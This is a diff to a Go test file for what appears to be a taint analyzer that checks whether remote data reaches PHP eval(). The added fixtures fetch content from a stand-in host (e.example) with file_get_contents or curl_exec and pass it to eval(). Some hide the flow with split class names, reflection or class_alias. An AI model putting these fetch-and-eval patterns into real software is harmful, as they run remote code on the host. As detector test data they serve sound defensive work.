@@ -50,8 +50,8 @@ func TestComparedValueCarriesNothingRemote(t *testing.T) {
 func TestComparedXMLRPCType(t *testing.T) {
 	const wrapper = `function parseHeaders(&$data) { return trim($data); }
 function makeClient($class) { return new $class(); }
-function build($h, $decode, $prefix) {
-	$msig = $decode(curl_exec($h));
+function build($h, $prefix) {
+	$msig = decode(curl_exec($h));
 	$innercode = '';
 	for ($i = 1; $i < count($msig); $i++) {
 		if (is_array($msig)) {
@@ -66,7 +66,7 @@ function build($h, $decode, $prefix) {
 	}
 	return $innercode;
 }
-eval(build($h, $decode, 'xmlrpc'));`
+eval(build($h, 'xmlrpc'));`
 	if n := evalFlows(t, wrapper); n != 0 {
 		t.Errorf("%d flows through a checked XML-RPC type", n)
 	}
@@ -314,6 +314,10 @@ $v = $r->newInstanceArgs([curl_exec($h)]); if ($v == 'a') { $c = "$v"; } eval($c
 $v = $r->$make(curl_exec($h)); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"imported file object": `use SplFileObject as Input;
 $v = new Input(curl_exec($h)); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"computed method": `$make = 'new' . 'Instance'; $r = new ReflectionClass('SplFile' . 'Object');
+$v = $r->$make('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"class alias": `class_alias('SplFile' . 'Object', 'Input');
+$v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"computed class held elsewhere": `function build($h) {
 	$name = 'SplFile' . 'Object';
 	$o = (new $name('data:,a%0A' . curl_exec($h)));
